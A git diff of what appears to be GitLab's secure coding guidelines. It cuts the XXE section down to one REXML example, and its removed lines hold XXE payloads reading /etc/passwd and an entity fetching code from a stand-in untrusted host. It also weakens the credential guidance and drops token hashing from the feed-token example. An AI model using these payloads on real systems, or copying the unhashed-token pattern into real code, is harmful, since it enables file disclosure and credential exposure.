@@ -21,7 +21,7 @@ For each of the vulnerabilities listed in this document, AppSec aims to have a S
 | [JWT](#json-web-tokens-jwt) | Pending | ❌ |
 | [SSRF](#server-side-request-forgery-ssrf) | [1](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_insecure_url-1.yml), [2](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_insecure_http.yml?ref_type=heads)  | ✅ |
 | [XSS](#xss-guidelines) | [1](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_xss_redirect.yml), [2](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_xss_html_safe.yml)  | ✅ |
-| [XXE](#xml-external-entities) | [1](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_xml_injection_change_unsafe_nokogiri_parse_option.yml?ref_type=heads), [2](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_xml_injection_initialize_unsafe_nokogiri_parse_option.yml?ref_type=heads), [3](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_xml_injection_set_unsafe_nokogiri_parse_option.yml?ref_type=heads), [4](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_xml_injection_unsafe_xml_libraries.yml?ref_type=heads)  | ✅ |
+| [XXE](#xml-external-entities) | Pending | ❌ |
 | [Path traversal](#path-traversal-guidelines) (Ruby) | [1](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_path_traversal.yml?ref_type=heads) | ✅ |
 | [Path traversal](#path-traversal-guidelines) (Go) | [1](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/merge_requests/39)  | ✅ |
 | [OS command injection](#os-command-injection-guidelines) (Ruby) | [1](https://gitlab.com/gitlab-com/gl-security/product-security/appsec/sast-custom-rules/-/blob/main/secure-coding-guidelines/ruby/ruby_command_injection.yml?ref_type=heads) | ✅ |
@@ -689,31 +689,7 @@ References:
 
 XML external entity (XXE) injection is a type of attack against an application that parses XML input. This attack occurs when XML input containing a reference to an external entity is processed by a weakly configured XML parser. It can lead to disclosure of confidential data, denial of service, server-side request forgery, port scanning from the perspective of the machine where the parser is located, and other system impacts.
 
-### XXE mitigation in Ruby
-
-The two main ways we can prevent XXE vulnerabilities in our codebase are:
-
-Use a safe XML parser: We prefer using Nokogiri when coding in Ruby. Nokogiri is a great option because it provides secure defaults that protect against XXE attacks. For more information, see the [Nokogiri documentation on parsing an HTML / XML Document](https://nokogiri.org/tutorials/parsing_an_html_xml_document.html#parse-options).
-
-When using Nokogiri, be sure to use the default or safe parsing settings, especially when working with unsanitized user input. Do not use the following unsafe Nokogiri settings ⚠️:
-
-| Setting | Description |
-| ------ | ------ |
-| `dtdload` | Tries to validate DTD validity of the object which is unsafe when working with unsanitized user input. |
-| `huge` | Unsets maximum size/depth of objects that could be used for denial of service. |
-| `nononet` | Allows network connections. |
-| `noent` | Allows the expansion of XML entities and could result in arbitrary file reads. |
-
-### Safe XML Library
-
-```ruby
-require 'nokogiri'
-
-# Safe by default
-doc = Nokogiri::XML(xml_string)
-```
-
-### Unsafe XML Library, file system leak
+### Example
 
 ```ruby
 require 'rexml/document'
@@ -729,93 +705,19 @@ EOX
 
 # Parsing XML without proper safeguards
 doc = REXML::Document.new(xml)
-puts doc.root.text
-# This could output /etc/passwd
+puts doc.root.text  # This could output the contents of /etc/passwd
 ```
 
-### Noent unsafe setting initialized, potential file system leak
+### XXE mitigation in Ruby
+
+Use a safe XML parser: We prefer using Nokogiri when coding in Ruby. Nokogiri is a great option because it provides secure defaults that protect against XXE attacks. For more information, see the [Nokogiri documentation on parsing an HTML / XML Document](https://nokogiri.org/tutorials/parsing_an_html_xml_document.html#parse-options).
 
 ```ruby
 require 'nokogiri'
 
-# Vulnerable code
-xml = <<-EOX
-<?xml version="1.0" encoding="ISO-8859-1"?>
-<!DOCTYPE foo [
-  <!ELEMENT foo ANY >
-  <!ENTITY xxe SYSTEM "file:///etc/passwd" >]>
-<foo>&xxe;</foo>
-EOX
-
-# noent substitutes entities, unsafe when parsing XML
-po = Nokogiri::XML::ParseOptions.new.huge.noent
-doc = Nokogiri::XML::Document.parse(xml, nil, nil, po)
-puts doc.root.text  # This will output the contents of /etc/passwd
-
-##
-# User Database
-#
-# Note that this file is consulted directly only when the system is running
-...
+# Safe by default
+doc = Nokogiri::XML(xml_string)
 ```
-
-### Nononet unsafe setting initialized, potential malware execution
-
-```ruby
-require 'nokogiri'
-
-# Vulnerable code
-xml = <<-EOX
-<?xml version="1.0" encoding="ISO-8859-1"?>
-<!DOCTYPE foo [
-  <!ELEMENT foo ANY >
-  <!ENTITY xxe SYSTEM "http://untrustedhost.example.com/maliciousCode" >]>
-<foo>&xxe;</foo>
-EOX
-
-# In this example we use `ParseOptions` but select insecure options.
-# NONONET allows network connections while parsing which is unsafe, as is DTDLOAD!
-options = Nokogiri::XML::ParseOptions.new(Nokogiri::XML::ParseOptions::NONONET, Nokogiri::XML::ParseOptions::DTDLOAD)
-
-# Parsing the xml above would allow `untrustedhost` to run arbitrary code on our server.
-# See the "Impact" section for more.
-doc = Nokogiri::XML::Document.parse(xml, nil, nil, options)
-```
-
-### Noent unsafe setting set, potential file system leak
-
-```ruby
-require 'nokogiri'
-
-# Vulnerable code
-xml = <<-EOX
-<?xml version="1.0" encoding="ISO-8859-1"?>
-<!DOCTYPE foo [
-  <!ELEMENT foo ANY >
-  <!ENTITY xxe SYSTEM "file:///etc/passwd" >]>
-<foo>&xxe;</foo>
-EOX
-
-# setting options may also look like this, NONET disallows network connections while parsing safe
-options = Nokogiri::XML::ParseOptions::NOENT | Nokogiri::XML::ParseOptions::NONET
-
-doc = Nokogiri::XML(xml, nil, nil, options) do |config|
-  config.nononet  # Allows network access
-  config.noent  # Enables entity expansion
-  config.dtdload # Enables DTD loading
-end
-
-puts doc.to_xml
-# This could output the contents of /etc/passwd
-```
-
-### Impact
-
-XXE attacks can lead to multiple critical and high severity issues, like arbitrary file read, remote code execution, or information disclosure.
-
-### When to consider
-
-When working with XML parsing, particularly with user-controlled inputs.
 
 ## Path Traversal guidelines
 
@@ -1644,9 +1546,9 @@ This sensitive data must be handled carefully to avoid leaks which could lead to
 
 ### At rest
 
-- Credentials must be stored as salted hashes, at rest, where the plaintext value itself does not need to be retrieved.
+- Credentials must be encrypted while at rest (database or file) with `encrypts`.
   - When the intention is to only compare secrets, store only the salted hash of the secret instead of the encrypted value.
-  - If the plain text value of the credentials needs to be retrieved, those credentials must be encrypted at rest (database or file) with [`encrypts`](#examples-5).
+- Salted hashes should be used to store any sensitive value where the plaintext value itself does not need to be retrieved.
 - Never commit credentials to repositories.
   - The [Gitleaks Git hook](https://gitlab.com/gitlab-com/gl-security/security-research/gitleaks-endpoint-installer) is recommended for preventing credentials from being committed.
 - Never log credentials under any circumstance. Issue [#353857](https://gitlab.com/gitlab-org/gitlab/-/issues/353857) is an example of credential leaks through log file.
@@ -1708,13 +1610,13 @@ class WebHookLog < ApplicationRecord
 end
 ```
 
-Using [the `TokenAuthenticatable` concern](token_authenticatable.md) to create a prefixed token **and** store the hashed value of the token, at rest:
+Using [the `TokenAuthenticatable` concern](token_authenticatable.md) to create a prefixed token:
 
 ```ruby
 class User
   FEED_TOKEN_PREFIX = 'glft-'
 
-  add_authentication_token_field :feed_token, digest: true, format_with_prefix: :prefix_for_feed_token
+  add_authentication_token_field :feed_token, format_with_prefix: :prefix_for_feed_token
 
   def prefix_for_feed_token
     FEED_TOKEN_PREFIX
